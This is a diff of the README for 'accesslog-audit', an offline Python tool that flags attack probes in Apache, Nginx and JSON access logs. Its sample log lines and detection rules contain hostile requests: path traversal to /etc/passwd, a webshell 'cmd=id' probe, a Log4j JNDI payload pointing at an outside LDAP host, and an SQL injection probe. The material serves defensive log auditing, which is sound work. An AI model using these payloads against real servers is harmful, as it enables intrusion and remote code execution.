@@ -1,40 +1,22 @@
 # accesslog-audit
 
-`accesslog-audit` is an offline Python CLI that triages Apache and Nginx
-access logs. It highlights path traversal, injection probes, sensitive paths,
-scanner user agents, unusual HTTP methods, and clients with many errors or
-authentication failures. Version **0.1.0**.
+`accesslog-audit` is an offline Python CLI that audits web access logs. It detects traversal, injection, webshell probes, SSRF attempts, scanner user agents, suspicious methods, and abusive clients. Version **0.2.0**.
 
-It reads local files only. It never sends requests, resolves hosts, or
-contacts the network.
+It reads local files only. It never edits configuration, runs external tools, or contacts the network.
 
-## Input format
+## What it checks
 
-Common and combined access log lines are supported. Combined lines include
-referer and user agent fields; common lines stop after the response size.
-Empty lines are ignored. Malformed lines are counted. Request paths are URL
-decoded twice for matching, so single and double percent-encoding are both
-checked.
+- Parses Apache/Nginx common and combined log lines, plus JSON-lines access logs (auto-detected).
+- **high** – `path_traversal`, `injection_attempt`, `log4j_jndi`, and `webshell_probe`.
+- **medium** – `sensitive_path`, `scanner_user_agent`, `suspicious_method`, and `ssrf_attempt` (cloud metadata endpoints and URL parameters).
+- **low** – `server_error_burst` when a client exceeds `--max-5xx` (default 10), plus high 404 and 401/403 thresholds.
+- Per-client summary with rule counts, text, JSON, and SARIF output.
 
-## Checks
+Malformed or unreadable records are counted and reported, not raised as errors.
 
-- **high – `path_traversal`:** decoded path contains `../` or `..\`, or the raw
-  path contains `%2e%2e`.
-- **high – `injection_attempt`:** decoded path or query matches a small set of
-  SQL injection, script injection, or command injection patterns.
-- **medium – `sensitive_path`:** path targets common sensitive files or admin
-  panels such as `/.env`, `/.git`, `/wp-admin`, `/phpmyadmin`,
-  `/server-status`, `/actuator`, or `/etc/passwd`.
-- **medium – `scanner_user_agent`:** user agent contains a known scanner token
-  such as `sqlmap`, `nikto`, `nuclei`, `gobuster`, `ffuf`, or `wpscan`.
-- **medium – `suspicious_method`:** method is `TRACE`, `TRACK`, or `CONNECT`.
-- **medium – `high_error_client`:** a client gets at least `--max-404` 404
-  responses (default 20).
-- **medium – `auth_failure_burst`:** a client gets at least
-  `--max-auth-failures` 401 or 403 responses (default 10).
+## Input formats
 
-Findings for path, injection, scanner, and method rules are grouped per client
-and per rule. Each finding includes a count and up to three examples.
+Apache/Nginx combined format and JSON-lines logs with common fields such as `remote_addr`/`client_ip`, `request`/`method`/`uri`, `status`, and `http_user_agent`. JSON lines are detected automatically when the first non-empty line starts with `{`.
 
 ## Install
 
@@ -54,31 +36,42 @@ python -m pip install -e ".[dev]"
 
 ```bash
 accesslog-audit access.log
-accesslog-audit access.log --json
-accesslog-audit access.log --max-404 10 --max-auth-failures 5
-accesslog-audit access.log --fail-on-findings
+accesslog-audit access.jsonl --max-5xx 5 --fail-on high
+accesslog-audit access.log --min-severity medium --format sarif
+accesslog-audit access.log --ignore log4j_jndi --write-baseline web-baseline.json
 python -m accesslog_audit access.log
 ```
 
-Options:
+### Common CI gate options
 
 | Option | Meaning |
 | --- | --- |
-| `--json` | Print a machine-readable JSON report |
-| `--max-404 N` | 404 responses per client for `high_error_client` (default: 20) |
-| `--max-auth-failures N` | 401/403 responses per client for `auth_failure_burst` (default: 10) |
-| `--fail-on-findings` | Exit with status 1 when at least one finding is reported |
-| `--version` | Print the version |
+| `--format {text,json,sarif}` | Output format (default: `text`). `--json` is kept as an alias for `--format json`. |
+| `--min-severity {low,medium,high}` | Only report findings at or above this severity (default: `low`). |
+| `--fail-on {any,high,medium,low}` | Exit with status 1 when a remaining finding meets the threshold (`--fail-on-findings` is an alias for `--fail-on any`). |
+| `--ignore RULE[,RULE]` | Drop findings whose rule matches the comma-separated names or glob patterns. |
+| `--baseline FILE` | Hide findings whose fingerprint exists in a baseline JSON file. |
+| `--write-baseline FILE` | Write the current finding fingerprints to FILE and exit 0. |
+| `--version` | Print the version. |
 
-Exit codes: `0` for a completed scan, `1` when `--fail-on-findings` is set and
-findings remain, `2` when no input file could be read. Unreadable files produce
-warnings on stderr and entries in `errors`.
+Exit codes: `0` for a completed scan with no failing condition, `1` when a `--fail-on` condition is met by findings that remain after ignore, baseline, and severity filtering, and `2` when no input file could be read or the baseline file is invalid. Unreadable files produce warnings on stderr and entries in `errors`. `--write-baseline` always exits `0` after a successful scan.
+
+Baseline entries store a truncated SHA-256 fingerprint of each finding, computed from stable fields only (rule, message, source, and similar values) and ignoring volatile fields such as line numbers, counts, examples, and timestamps. To refresh an accepted-risk baseline:
+
+```bash
+accesslog-audit access.log --write-baseline baseline.json
+accesslog-audit access.log --baseline baseline.json --fail-on any --format sarif > report.sarif
+```
 
 ### Real output example
 
-Input `access.log` had 7 requests from `203.0.113.5` and 1 malformed line:
-a normal request, `/.env`, `/..%2fetc/passwd`, a SQL injection probe,
-a `sqlmap` request, a `TRACE` request, and a 404.
+Input `access.log`:
+
+```text
+203.0.113.20 - - [18/Dec/2026:00:00:01 +0000] "GET /../../etc/passwd HTTP/1.1" 400 0 "-" "curl/8.0"
+203.0.113.21 - - [18/Dec/2026:00:00:02 +0000] "GET /shell.php?cmd=id HTTP/1.1" 200 120 "-" "Mozilla/5.0"
+203.0.113.22 - - [18/Dec/2026:00:00:03 +0000] "GET /?q=${jndi:ldap://203.0.113.9/a} HTTP/1.1" 404 0 "-" "Mozilla/5.0"
+```
 
 Command:
 
@@ -86,55 +79,37 @@ Command:
 accesslog-audit access.log
 ```
 
-Real output:
+Output:
 
 ```text
-Scanned 1 file(s): 7 request(s), 1 malformed line(s), 1 client(s), 1 flagged.
+Scanned 1 file(s): 3 request(s), 0 malformed line(s), 3 client(s), 3 flagged.
 Findings (5):
-  [HIGH] 203.0.113.5 injection_attempt: request paths contain SQL, script, or command injection markers examples=/login?q=1%27%20OR%201%3D1
-  [HIGH] 203.0.113.5 path_traversal: request paths contain directory traversal sequences examples=/..%2fetc/passwd
-  [MEDIUM] 203.0.113.5 scanner_user_agent: user agent matches a known scanner or attack tool examples=sqlmap/1.7
-  [MEDIUM] 203.0.113.5 sensitive_path: request paths target common sensitive files or admin panels examples=/.env, /..%2fetc/passwd
-  [MEDIUM] 203.0.113.5 suspicious_method: unusual HTTP method observed examples=TRACE /admin
+  [HIGH] 203.0.113.20 path_traversal: request paths contain directory traversal sequences examples=/../../etc/passwd
+  [HIGH] 203.0.113.21 webshell_probe: request matches a webshell or command parameter marker examples=/shell.php?cmd=id
+  [HIGH] 203.0.113.22 log4j_jndi: request contains a Log4j JNDI lookup payload examples=/?q=${jndi:ldap://203.0.113.9/a}
+  [MEDIUM] 203.0.113.20 sensitive_path: request paths target common sensitive files or admin panels examples=/../../etc/passwd
+  [MEDIUM] 203.0.113.21 sensitive_path: request paths target common sensitive files or admin panels examples=/shell.php?cmd=id
 Clients:
-  203.0.113.5: requests=7 4xx=1 5xx=0 404=1 auth_failures=0 flagged=yes
+  203.0.113.20: requests=1 4xx=1 5xx=0 404=0 auth_failures=0 flagged=yes
+  203.0.113.21: requests=1 4xx=0 5xx=0 404=0 auth_failures=0 flagged=yes
+  203.0.113.22: requests=1 4xx=1 5xx=0 404=1 auth_failures=0 flagged=yes
 ```
-
-With `--json`, the report contains `summary`, `thresholds`, `findings`,
-`clients`, and `errors`. Each finding has `client`, `rule`, `severity`,
-`count`, `examples`, and `message`.
 
 ## Tests and CI
 
 ```bash
-ruff check .
 ruff format --check .
+ruff check .
 mypy src
-pytest --cov=accesslog_audit --cov-branch --cov-fail-under=85
+pytest -q --cov=accesslog_audit --cov-branch --cov-fail-under=90
+python -m build
 ```
 
-CI runs these checks on Python 3.10, 3.11, and 3.12. A `v*` tag runs the
-release workflow, checks the tag against `pyproject.toml`, builds the wheel and
-source distribution, and uploads both to a GitHub release.
+The GitHub Actions workflow runs the same checks on Python 3.10, 3.11, and 3.12 and enforces 90% branch coverage. Tests cover parsers, analyzers, CLI behavior, gate and baseline logic, corrupt input, and seeded fuzz cases.
 
 ## Honest limits
 
-- Patterns are heuristic and can flag legitimate requests. Security scanners
-  and penetration tests authorized by the site owner produce the same signs
-  as hostile probes. Review findings before blocking a client.
-- Only common and combined access log formats are parsed. JSON logs, W3C
-  extended logs, load balancer logs, and container runtime formats are not
-  supported.
-- Client identity is the logged remote address. Behind a proxy or CDN, this is
-  the proxy address unless the log format includes the real client elsewhere.
-- User-agent strings can be spoofed and often are. A missing scanner token does
-  not mean the client is benign.
-- Injection patterns cover common SQL, script, and command markers only. They
-  do not decode every encoding, parse headers, inspect request bodies, or
-  confirm that an attack succeeded.
-- Status-code thresholds count the whole input file. There is no time window,
-  sliding rate, or baseline per endpoint.
-- Findings are grouped per client and rule. Distinct evidence beyond the first
-  three examples is counted but not displayed.
-- Paths with query strings are matched as one string. The tool does not split
-  or score individual query parameters.
+- Threshold checks aggregate the whole input per client and do not respect time windows.
+- JSON log field names are matched heuristically; logs with unusual schemas may be counted as malformed.
+- URL-encoded payloads are inspected after one decoding pass.
+- Detection is heuristic and meant to speed up human review; it is not a compliance certification or a replacement for reading the configuration.
